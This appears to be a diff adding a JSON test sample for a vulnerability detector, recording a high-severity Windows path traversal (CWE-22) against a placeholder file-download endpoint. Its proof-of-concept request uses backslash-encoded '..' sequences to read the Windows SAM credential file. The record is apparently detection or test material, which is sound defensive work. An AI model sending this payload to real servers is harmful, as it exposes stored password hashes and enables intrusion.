@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0034",
+  "vuln_type": "path_traversal",
+  "cwe": "CWE-22",
+  "title": "文件下载接口 Windows 路径穿越",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "files.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://files.example.com/download?file=..%5C..%5Cwindows%5Csystem32%5Cconfig%5Csam",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://files.example.com/"
+    },
+    "query": {"file": "..\\..\\windows\\system32\\config\\sam"},
+    "client_ip": "198.51.100.150"
+  },
+  "description": "边界样本：反斜杠形式的 Windows 路径穿越载荷"
+}
